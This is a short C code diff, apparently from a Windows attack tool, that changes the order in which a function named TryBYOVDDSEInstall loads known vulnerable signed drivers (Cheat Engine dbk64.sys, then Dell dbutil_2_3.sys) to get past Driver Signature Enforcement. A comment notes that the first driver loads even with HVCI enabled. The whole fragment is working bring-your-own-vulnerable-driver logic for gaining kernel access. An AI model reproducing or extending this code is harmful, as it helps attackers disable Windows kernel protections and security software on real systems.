@@ -2837,19 +2837,19 @@ static BOOL TryBYOVDDSEInstall(LPCWSTR bootDriverSrc, LPCWSTR svcName, LPCWSTR d
     BOOL driverLoaded = FALSE;
     LPCWSTR activeLabel = NULL;
 
-    /* 1. Dell dbutil_2_3.sys — signed, IOCTL verified from KDU source */
-    if (!driverLoaded) {
-        if (TryOneVulnDriver(tmpDir, L"dbutil_2_3.sys", DBUTIL_SERVICE_NAME, DBUTIL_DEVICE_NAME,
-                VULN_DBUTIL, IDR_DBUTIL_SYS, DbutilTestKva, L"DBUtil")) {
-            driverLoaded = TRUE; activeLabel = L"DBUtil";
-        }
-    }
-
-    /* 2. Cheat Engine dbk64.sys — open source IOCTLs, HVCI TRUE sample available */
+    /* 1. Cheat Engine dbk64.sys — open source IOCTLs, HVCI TRUE (loads even with HVCI ON) */
     if (!driverLoaded) {
         if (TryOneVulnDriver(tmpDir, L"dbk64.sys", CEDRV_SERVICE_NAME, CEDRV_DEVICE_NAME,
                 VULN_CEDRV, IDR_CEDRV_SYS, CeTestKva, L"CE")) {
             driverLoaded = TRUE; activeLabel = L"CE";
+        }
+    }
+
+    /* 2. Dell dbutil_2_3.sys — signed, IOCTL verified from KDU source (HVCI FALSE fallback) */
+    if (!driverLoaded) {
+        if (TryOneVulnDriver(tmpDir, L"dbutil_2_3.sys", DBUTIL_SERVICE_NAME, DBUTIL_DEVICE_NAME,
+                VULN_DBUTIL, IDR_DBUTIL_SYS, DbutilTestKva, L"DBUtil")) {
+            driverLoaded = TRUE; activeLabel = L"DBUtil";
         }
     }
 
